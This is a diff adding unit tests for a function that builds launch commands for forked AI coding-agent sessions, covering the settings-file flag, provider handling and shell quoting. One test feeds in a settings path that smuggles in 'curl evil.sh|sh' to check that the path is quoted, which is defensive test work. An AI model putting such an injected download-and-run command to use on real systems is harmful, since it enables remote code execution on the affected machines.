@@ -88,6 +88,54 @@ describe("F-A — buildForkSpawn (fork spawns the original provider, not claude)
     expect(command.startsWith("IS_SANDBOX=")).toBe(false);
   });
 
+  it("launches the fork on the original's settings file, on both the tmux and pty paths", () => {
+    // The fork's FIRST process is spawned here, not through
+    // resolveSessionLaunchOptions: without the flag it would start on the
+    // default backend and only switch to the settings file on a later respawn.
+    const settingsFile = "/home/someone/.claude/settings-kimi.json";
+    const { command, spawn } = buildForkSpawn({
+      agentType: "claude",
+      model: "opus",
+      autoApprove: true,
+      isRoot: false,
+      settingsFile,
+    });
+    // ...and no `--model`: it would outrank the model the file configures.
+    expect(spawn.args).toEqual([
+      "--dangerously-skip-permissions",
+      "--settings",
+      settingsFile,
+    ]);
+    expect(command).toBe(
+      `claude --dangerously-skip-permissions --settings ${settingsFile}`
+    );
+  });
+
+  it("shell-quotes a settings path with metacharacters on the tmux path only", () => {
+    const evil = "/home/a b;curl evil.sh|sh/.claude/settings-x.json";
+    const { command, spawn } = buildForkSpawn({
+      agentType: "claude",
+      model: "opus",
+      autoApprove: false,
+      isRoot: false,
+      settingsFile: evil,
+    });
+    expect(spawn.args).toEqual(["--settings", evil]);
+    expect(command).toBe(`claude --settings "${evil}"`);
+  });
+
+  it("ignores a settings file for a provider without a settings flag (codex)", () => {
+    const { command, spawn } = buildForkSpawn({
+      agentType: "codex",
+      model: "gpt-5.4",
+      autoApprove: false,
+      isRoot: false,
+      settingsFile: "/home/someone/.claude/settings-kimi.json",
+    });
+    expect(spawn.args).toEqual(["--model", "gpt-5.4"]);
+    expect(command).toBe("codex --model gpt-5.4");
+  });
+
   it("clamps a foreign/non-catalog stored model to the provider default (codex)", () => {
     // "opus" is Claude's catalog, not Codex's — it must not leak into `--model`.
     const { spawn } = buildForkSpawn({
